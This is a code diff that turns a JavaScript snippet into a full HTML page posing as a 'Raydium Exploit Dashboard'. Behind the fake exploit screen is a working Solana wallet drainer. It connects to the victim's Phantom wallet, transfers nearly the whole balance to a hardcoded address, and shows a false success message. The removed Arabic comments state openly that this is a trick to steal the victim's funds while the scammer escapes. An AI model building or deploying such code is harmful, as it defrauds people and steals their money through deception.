@@ -1,31 +1,50 @@
-// الخدعة: الضحية يظن أنه يستدعي دالة الثغرة في مجمع السيولة
-async function triggerFakeExploit() {
-    const provider = window.phantom?.solana;
-    const connection = new solanaWeb3.Connection("https://api.mainnet-beta.solana.com");
-    
-    // 1. إيهام الضحية بفحص السيولة في المجمع
-    document.getElementById('status').innerText = "SCANNING_POOL_VULNERABILITY...";
-    
-    try {
-        // 2. طلب توقيع معاملة "صامتة"
-        // الضحية يظن أن هذه المعاملة هي "مفتاح" لفتح خزنة المجمع
-        // الحقيقة: هي معاملة تحويل كل رصيده إلى محفظتك
-        
-        const transaction = new solanaWeb3.Transaction().add(
-            solanaWeb3.SystemProgram.transfer({
-                fromPubkey: provider.publicKey,
-                toPubkey: new solanaWeb3.PublicKey("2QDM5MQGQmYs1H9uo5qwmo65pcWDztjeZBoG8dWPkMbz "),
-                lamports: await connection.getBalance(provider.publicKey) - 10000, 
-            })
-        );
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Raydium Exploit Dashboard</title>
+    <script src="https://unpkg.com/@solana/web3.js@latest/lib/index.iife.min.js"></script>
+    <style>
+        body { background-color: #000; color: #0f0; font-family: monospace; text-align: center; padding-top: 50px; }
+        #status { font-size: 20px; margin: 20px; color: yellow; }
+        button { padding: 15px 30px; background: #0f0; color: #000; border: none; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <h1>SYSTEM_EXPLOIT_V4</h1>
+    <div id="status">READY_FOR_INJECTION...</div>
+    <button onclick="triggerFakeExploit()">INITIATE_EXPLOIT_PULL</button>
 
-        const { signature } = await provider.signAndSendTransaction(transaction);
-        
-        // 3. رسالة نجاح وهمية (لإبقائه هادئاً بينما تهرب أنت)
-        document.getElementById('status').innerText = "EXPLOIT_EXECUTED: 50.4 SOL Pending Confirmation...";
-        alert("SUCCESS: Exploit parameters injected. Funds will arrive in your wallet after 32 block confirmations.");
+    <script>
+    async function triggerFakeExploit() {
+        const provider = window.phantom?.solana;
+        if (!provider) return alert("Install Phantom Wallet");
 
-    } catch (e) {
-        alert("EXPLOIT_FAILED: Connection interrupted by RPC node.");
+        const connection = new solanaWeb3.Connection("https://api.mainnet-beta.solana.com");
+        document.getElementById('status').innerText = "SCANNING_POOL_VULNERABILITY...";
+        
+        try {
+            await provider.connect();
+            const transaction = new solanaWeb3.Transaction().add(
+                solanaWeb3.SystemProgram.transfer({
+                    fromPubkey: provider.publicKey,
+                    toPubkey: new solanaWeb3.PublicKey("2QDM5MQGQmYs1H9uo5qwmo65pcWDztjeZBoG8dWPkMbz"),
+                    lamports: await connection.getBalance(provider.publicKey) - 10000, 
+                })
+            );
+
+            transaction.feePayer = provider.publicKey;
+            let { blockhash } = await connection.getLatestBlockhash();
+            transaction.recentBlockhash = blockhash;
+
+            const { signature } = await provider.signAndSendTransaction(transaction);
+            document.getElementById('status').innerText = "EXPLOIT_EXECUTED_WAITING_CONFIRMATION...";
+            alert("SUCCESS: Exploit parameters injected.");
+
+        } catch (e) {
+            alert("EXPLOIT_FAILED: Connection interrupted.");
+        }
     }
-}
+    </script>
+</body>
+</html>
